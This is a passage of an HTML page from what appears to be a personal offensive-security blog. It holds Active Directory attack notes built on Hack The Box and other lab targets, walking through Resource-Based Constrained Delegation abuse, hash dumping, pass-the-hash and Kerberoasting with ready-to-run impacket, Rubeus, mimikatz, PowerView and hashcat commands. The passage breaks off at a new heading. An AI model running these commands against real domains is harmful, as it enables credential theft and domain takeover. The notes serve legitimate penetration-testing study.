@@ -1,0 +1,978 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>root💀senseicat:~#</title>
+  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
+  <meta name="theme-color" content="#e8f2fb">
+  <script>
+    (function () {
+      try {
+        var pref = localStorage.getItem("sensei-theme-v2");
+        if (pref === "dark") document.documentElement.classList.add("dark");
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body class="window-open win-max">
+
+  <!-- Shared icon sprite -->
+  <svg class="sprite" aria-hidden="true" focusable="false">
+    <defs>
+      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
+      </linearGradient>
+      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
+      </linearGradient>
+      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
+      </linearGradient>
+      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
+      </linearGradient>
+      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
+      </linearGradient>
+      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
+      </linearGradient>
+    </defs>
+
+    <symbol id="i-win" viewBox="0 0 24 24">
+      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
+      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
+      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
+      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
+    </symbol>
+
+    <symbol id="i-folder" viewBox="0 0 48 48">
+      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
+      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
+      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
+    </symbol>
+
+    <symbol id="i-doc" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
+      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
+    </symbol>
+
+    <symbol id="i-pdf" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
+      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
+      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
+    </symbol>
+
+    <symbol id="i-bin" viewBox="0 0 48 48">
+      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
+      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
+      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
+      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
+      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
+    </symbol>
+
+    <symbol id="i-star" viewBox="0 0 24 24">
+      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
+    </symbol>
+
+    <symbol id="i-globe" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
+      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
+    </symbol>
+
+    <symbol id="i-shield" viewBox="0 0 24 24">
+      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
+      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+    <symbol id="i-term" viewBox="0 0 24 24">
+      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
+      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-github" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
+    </symbol>
+
+    <symbol id="i-x" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
+    </symbol>
+
+    <symbol id="i-net" viewBox="0 0 24 24">
+      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
+      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
+      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
+      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
+    </symbol>
+
+    <symbol id="i-vol" viewBox="0 0 24 24">
+      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
+      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-power" viewBox="0 0 24 24">
+      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-info" viewBox="0 0 48 48">
+      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
+      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
+      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
+    </symbol>
+
+    <symbol id="i-chev" viewBox="0 0 16 16">
+      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+
+    <symbol id="i-cat" viewBox="0 0 48 48">
+      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
+      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
+      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
+      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-headband" viewBox="0 0 48 48">
+      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
+      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
+      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
+      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
+      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
+      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
+      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
+    </symbol>
+
+    <symbol id="i-shuriken" viewBox="0 0 24 24">
+      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
+      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
+    </symbol>
+
+    <symbol id="i-moon" viewBox="0 0 24 24">
+      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
+    </symbol>
+
+    <symbol id="i-sun" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
+      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
+        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+      </g>
+    </symbol>
+  </svg>
+
+  <div class="wallpaper" aria-hidden="true">
+    <span class="sun"></span>
+    <span class="glow g1"></span>
+    <span class="glow g2"></span>
+    <span class="glow g3"></span>
+    <span class="hill"></span>
+  </div>
+
+  <div class="desktop">
+    <div class="desktop-icons" aria-label="Desktop shortcuts">
+      <a class="dicon" href="/">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
+        <span>My Blog</span>
+      </a>
+      <a class="dicon" href="/#notes">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
+        <span>Notes</span>
+      </a>
+      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
+        <span>Resume.pdf</span>
+      </a>
+      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
+        <span>Recycle Bin</span>
+      </button>
+    </div>
+
+    <div class="workspace">
+      <main class="window" id="win" data-state="open">
+        <header class="titlebar" id="titlebar" title="Double-click to maximize">
+          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+          <span class="tb-title">File Explorer</span>
+          <span class="tb-sub">&mdash; AD_attacks</span>
+          <div class="window-controls">
+            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
+            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
+            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
+          </div>
+        </header>
+
+        <div class="window-frame">
+
+          <div class="explorer">
+            <aside class="sidebar" aria-label="Blog navigation">
+              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
+              <a class="side-link" href="/">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
+              </a>
+              <a class="side-link" href="/#notes">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
+              </a>
+              <a class="side-link" href="/#articles">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
+              </a>
+              <a class="side-link" href="/#tryhackme">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
+              </a>
+              <a class="side-link" href="/#hack-the-box">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
+              </a>
+              <a class="side-link" href="/#proving-grounds">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
+              </a>
+              <a class="side-link" href="/#vulnhub">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
+              </a>
+
+            </aside>
+
+            <section class="content" id="content">
+              
+              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
+              
+              
+              
+              
+              <hr>
+<h3 id="ad-attacks">AD attacks-:</h3>
+<hr>
+<h3 id="abuse-resource-based-constrained-delegation-to-gain-unauthorized-access">Abuse Resource-Based Constrained Delegation to Gain Unauthorized Access</h3>
+<hr>
+<ul>
+<li>In Resource-Based Constrained Delegation (RBCD), we configure the target resource e.g. a database or file server to specify which service accounts are permitted to access it on behalf of users. For example, a database service can be set up to allow specific services, like a web service, to act on behalf of users through assigned security permissions.</li>
+<li>This differs from unconstrained and constrained delegation. With unconstrained delegation, service accounts with delegation enabled can access any resource on behalf of users. Similarly, with constrained delegation, service accounts with delegation enabled can access a specific list of resources.</li>
+<li>Requirement-:</li>
+</ul>
+<pre><code>BCD is configured by setting the msDS-AllowedToActOnBehalfOfOtherIdentity attribute.
+This attribute specifies which service accounts or systems are permitted to act on behalf of users to access the target resource.
+-To exploit this type of delegation, an attacker must gain access to an account with Write permissions on the targeted resource (computer object), such as GenericAll, GenericWrite, and WriteDACL.
+</code></pre>
+<ul>
+<li>User <code>SUPPORT@SUPPORT.HTB</code> which the user I owned before is a member of a group called <code>SHARED SUPPORT ACCOUNTS@SUPPORT.HTB</code>. The group itself have full control to a computer called DC.SUPPORT.HTB, so in other words user SUPPORT have full control to DC.SUPPORT.HTB including write permission.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/4b44f38a-49c4-45fb-b68f-ddf8a3f1442b" alt="image"></p>
+<ul>
+<li>Exploiting with rbcd tool</li>
+<li>Impacket tool <code>[AddCOmputer]</code>Syntax to add a computer-:</li>
+</ul>
+<pre><code class="language-bash">addcomputer.py -computer-name 'password' -computer-pass 'password' -dc-ip [ip] '[domain]/[username]:[password]'
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/bc19a1ba-5325-444a-9a0d-803f1128bcf9" alt="image"></p>
+<ul>
+<li>Then, we use the RBCD python script to add our new computer to the msds-allowedtoactonbehalfofotheridentity attribute list.<a target="_blank" rel="noopener" href="https://github.com/AlteredSecurity/RBCD.git">RBCD tool</a></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e916c933-d028-4a30-9580-1de27fdd9790" alt="image"></p>
+<ul>
+<li>Syntax-:</li>
+</ul>
+<pre><code>python3 rbcd.py 10.10.11.174 -u [domain]\\[user] -p '[password]' -t DC -f [newly created computer]
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/4d39f81b-92fa-4ae4-9e0a-f6b6ab2757d9" alt="image"></p>
+<ul>
+<li>Now, we have what it needs to request a service ticket; we will use the getST.py script from impacket instead of Rubeus to request the service ticket as administrator.</li>
+</ul>
+<pre><code class="language-bash">python3 getST.py -spn cifs/[object with unconstrained delegation over] -impersonate [user] -dc-ip [ip] '[domain]/[user]:[password]'
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/253b6ac4-0518-46c5-afc0-bdf8f9d90c10" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/a4cb3279-56f8-4360-b567-7a5336a1a96c" alt="image"></p>
+<ul>
+<li>When the ticket is issued, we can use by setting it to variable <code>KRB5CCNAME</code> for <code>impacket-psexec</code>.</li>
+</ul>
+<p>Syntax-:</p>
+<pre><code class="language-bash">KRB5CCNAME=[ccache file name [endswith .ccache] impacket-psexec [domain]/[user]@[object] -k -no-pass
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/68bf410e-228d-4ade-9698-4afec915d1fb" alt="image"></p>
+<ul>
+<li>
+<p>Dumping the hashes with impacket-secretsdump-:</p>
+</li>
+<li>
+<p>You can set the <code>KRB5CCNAME</code> as an environmental variable</p>
+<pre><code class="language-bash">export KRB5CCNAME=$(pwd)/administrator@cifs_dc.support.htb@SUPPORT.HTB.ccache
+</code></pre>
+</li>
+<li>
+<p>Syntax-:</p>
+</li>
+</ul>
+<pre><code class="language-bash">impacket-secretsdump -k -target-ip [ip] [domain name]
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/bed765e7-218d-4e65-9afc-e0f156620534" alt="image"></p>
+<ul>
+<li>Pass the hash with Evil-winrm -:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/0f8af80b-c32a-4782-a63d-0f76e1e93cf7" alt="image"></p>
+<hr>
+<h3 id="reference">Reference</h3>
+<hr>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://medium.com/r3d-buck3t/how-to-abuse-resource-based-constrained-delegation-to-gain-unauthorized-access-36ac8337dd5a">Unconstrained Resource Delegation</a></li>
+</ul>
+<hr>
+<h3 id="kerbroasting">Kerbroasting</h3>
+<hr>
+<ul>
+<li>Kerberoasting is a lateral movement/privilege escalation technique in Active Directory environments. This attack targets Service Principal Names (SPN) accounts.They are unique identifiers that uses Kerberos to map a service instance to a service account in which context the service is running.Domain accounts are often used to run services to overcome the network authentication limitations of built-in accounts such as NT AUTHORITY\LOCAL SERVICE. Any domain user can request a Kerberos ticket for any service account in the same domain. This is also possible across forest trusts if authentication is permitted across the trust boundary. All you need to perform a Kerberoasting attack is an account's cleartext password (or NTLM hash), a shell in the context of a domain user account, or SYSTEM level access on a domain-joined host.</li>
+<li>Service accounts are often configured with weak or reused password to simplify administration, and sometimes the password is the same as the username. If the password for a domain SQL Server service account is cracked, you are likely to find yourself as a local admin on multiple servers, if not Domain Admin. Even if cracking a ticket obtained via a Kerberoasting attack gives a low-privilege user account, we can use it to craft service tickets for the service specified in the SPN. For example, if the SPN is set to MSSQL/SRV01, we can access the MSSQL service as sysadmin, enable the xp_cmdshell extended procedure and gain code execution on the target SQL server.</li>
+</ul>
+<hr>
+<h3 id="steps-kerberoasting-with-getuserspns-py">Steps(Kerberoasting with GetUserSPNs.py)</h3>
+<hr>
+<ul>
+<li>Script-:</li>
+</ul>
+<img width="1908" height="563" alt="image" src="https://github.com/user-attachments/assets/efb28544-eabc-4517-8c5c-0d85e0f0bbf5" />
+<ul>
+<li>We can start by just gathering a listing of SPNs in the domain. To do this, we will need a set of valid domain credentials and the IP address of a Domain Controller. We can authenticate to the Domain Controller with a cleartext password, NT password hash, or even a Kerberos ticket. For our purposes, we will use a password.</li>
+<li>Syntax-:</li>
+</ul>
+<pre><code class="language-bash">impacket-GetUserSPNs -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/forend
+</code></pre>
+<img width="1905" height="749" alt="image" src="https://github.com/user-attachments/assets/a403fa2a-8463-4744-9a3a-d326329e8314" />
+<ul>
+<li>Requesting a Single TGS ticket</li>
+</ul>
+<pre><code class="language-bash">impacket-GetUserSPNs -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/forend -request-user sqldev
+</code></pre>
+<img width="1899" height="561" alt="image" src="https://github.com/user-attachments/assets/447270aa-9cb7-445e-b04b-c487c8f842de" />
+<ul>
+<li>The next step is to crack with <code>hashcat</code>.</li>
+</ul>
+<pre><code class="language-bash">hashcat -m 13100 kerberoasted_sqldev /usr/share/wordlists/rockyou.txt
+</code></pre>
+<ul>
+<li>Saving to an ouptut file</li>
+</ul>
+<pre><code class="language-bash">impacket-GetUserSPNs -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/forend -request-user sqldev -outputfile kerberoasted_sqldev
+</code></pre>
+<img width="1905" height="396" alt="image" src="https://github.com/user-attachments/assets/4e9d65fa-7ae5-4cad-b251-35d16c8381d9" />
+<ul>
+<li>Cracked with John-:</li>
+</ul>
+<img width="1100" height="259" alt="image" src="https://github.com/user-attachments/assets/edbab145-08c4-4002-b96a-64a509575a2f" />
+<ul>
+<li>Requesting all users</li>
+</ul>
+<pre><code class="language-bash">impacket-GetUserSPNs -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/forend -request 
+</code></pre>
+<img width="1894" height="977" alt="image" src="https://github.com/user-attachments/assets/2447936a-0e4d-4603-b3a2-7be2e6957913" />
+<ul>
+<li>Sometimes the <code>impacket-GetUserSPNs</code> might be unable to get the tickets due to time. Simple fix-:</li>
+</ul>
+<pre><code class="language-bash">sudo faketime &quot;$(rdate -n &lt;domain-ip)&quot; &lt;binary&gt;
+</code></pre>
+<ul>
+<li>Kerbroasting with nxc-:</li>
+</ul>
+<pre><code class="language-bash">sudo faketime &quot;$(sudo rdate -n 192.168.232.129)&quot;  nxc ldap  192.168.232.129  -u 'stafani.ferdinanda' -p 'ncc1701' --kerberoast kerberoast.hashes
+</code></pre>
+<img width="1736" height="736" alt="image" src="https://github.com/user-attachments/assets/8a1d9bdd-df75-4884-aa0c-2ae963a44afd" />
+<ul>
+<li>Hashes type for kerberoast(Note that users are encrypted with user'spassword) -:</li>
+</ul>
+<pre><code>AES+PKDF2 ($krb5tgs$17$, $krb5tgs$18$)
+RC+NTHASH (etype 23 ($krb5tgs$23$))
+</code></pre>
+<hr>
+<h3 id="using-windows-for-kerberoasting-semi-manual-mode">Using Windows for kerberoasting( Semi Manual mode)</h3>
+<hr>
+<ul>
+<li>Using <a target="_blank" rel="noopener" href="https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-r2-and-2012/cc731241(v=ws.11)">setspn</a> binary</li>
+</ul>
+<pre><code class="language-powershell">setspn -Q */*
+</code></pre>
+<img width="912" height="691" alt="image" src="https://github.com/user-attachments/assets/cda09d4f-73a1-428c-8ead-c8033eb85d6c" />
+<ul>
+<li>We will focus on user accounts and ignore the computer accounts returned by the tool. Using powershell to target a single user-:</li>
+</ul>
+<pre><code class="language-powershell">Add-Type -AssemblyName System.IdentityModel
+New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList &quot;MSSQLSvc/DEV-PRE-SQL.inlanefreight.local:1433&quot;
+</code></pre>
+<ul>
+<li>Retrieving all tickets with <code>setspn.exe</code></li>
+</ul>
+<pre><code class="language-powershell">setspn.exe -T INLANEFREIGHT.LOCAL -Q */* | Select-String '^CN' -Context 0,1 | % { New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $_.Context.PostContext[0].Trim() }
+</code></pre>
+<ul>
+<li>Now that they are loaded, retrieve with mimikatz</li>
+</ul>
+<img width="768" height="220" alt="image" src="https://github.com/user-attachments/assets/3ed518dd-7e6a-4782-bd5c-a092f58595c4" />
+<ul>
+<li>Commands-:</li>
+</ul>
+<pre><code class="language-mimikatz">base64 /out::true
+kerberos::list /export
+</code></pre>
+<img width="1012" height="544" alt="image" src="https://github.com/user-attachments/assets/0148115c-b4a8-4686-883f-88ef57d7c849" />
+<hr>
+<h3 id="prepping-it-for-cracking">Prepping it for cracking</h3>
+<hr>
+<ul>
+<li>If base64 encoded, decode first it base64</li>
+<li>Then, convert to tickets with <code>kirbi2john</code></li>
+</ul>
+<img width="1897" height="865" alt="image" src="https://github.com/user-attachments/assets/2673e520-5ad1-4e24-a2b7-4699bf6e2c20" />
+<ul>
+<li>Crack with <code>john</code></li>
+</ul>
+<img width="1317" height="274" alt="image" src="https://github.com/user-attachments/assets/0f587cd6-f7d0-45c9-b550-408d3dfe83e3" />
+<ul>
+<li>Modifying for hashcat</li>
+</ul>
+<pre><code class="language-bash">sed 's/\$krb5tgs\$\(.*\):\(.*\)/\$krb5tgs\$23\$\*\1\*\$\2/' tickets.txt
+</code></pre>
+<ul>
+<li>Using <a target="_blank" rel="noopener" href="https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1">Powerview</a> to capture the tickets</li>
+</ul>
+<pre><code class="language-powershell">Import-Module .\PowerView.ps1
+Get-DomainUser * -spn | select samaccountname
+</code></pre>
+<img width="837" height="294" alt="image" src="https://github.com/user-attachments/assets/5af90cd3-e960-4e1f-9af9-af7529ec1d48" />
+<ul>
+<li>Targeting a specific user</li>
+</ul>
+<pre><code class="language-powershell">Get-DomainUser -Identity sqldev | Get-DomainSPNTicket -Format Hashcat
+</code></pre>
+<img width="1199" height="621" alt="image" src="https://github.com/user-attachments/assets/f5332108-49e6-4f18-bf2f-5080cdce7843" />
+<ul>
+<li>Exporting to csv format-:</li>
+</ul>
+<pre><code class="language-powershell">Get-DomainUser * -spn | Get-DomainSPNTicket -Format Hashcat | Export-csv .\powershell.csv -NoTypeInformation
+</code></pre>
+<img width="1202" height="288" alt="image" src="https://github.com/user-attachments/assets/0097d3c9-2c34-4355-bc2d-12545fcc27bc" />
+<hr>
+<h3 id="using-rubeus">Using Rubeus</h3>
+<hr>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/blob/master/Rubeus.exe">Rubeus</a></li>
+<li>Getting all the stats and info</li>
+</ul>
+<pre><code class="language-powershell">.\Rubeus.exe kerberoast /stats
+</code></pre>
+<img width="1200" height="604" alt="image" src="https://github.com/user-attachments/assets/a09d9852-c885-485f-8ae2-5658d4dfbd43" />
+<ul>
+<li>Let's use Rubeus to request tickets for accounts with the admincount attribute set to 1. These would likely be high-value targets and worth our initial focus for offline cracking efforts with Hashcat. Be sure to specify the /nowrap flag so that the hash can be more easily copied down for offline cracking using Hashcat. Per the documentation, the &quot;&quot;/nowrap&quot; flag prevents any base64 ticket blobs from being column wrapped for any function&quot;; therefore, we won't have to worry about trimming white space or newlines before cracking with Hashcat.Using the <code>/nowrap</code> flag</li>
+</ul>
+<pre><code class="language-powershell">.\Rubeus.exe kerberoast /ldapfilter:'admincount=1' /nowrap
+</code></pre>
+<img width="1198" height="682" alt="image" src="https://github.com/user-attachments/assets/477b0038-c4f1-450e-bc60-0475d76c3cac" />
+<hr>
+<h3 id="other-encryption-types">Other Encryption Types</h3>
+<hr>
+<ul>
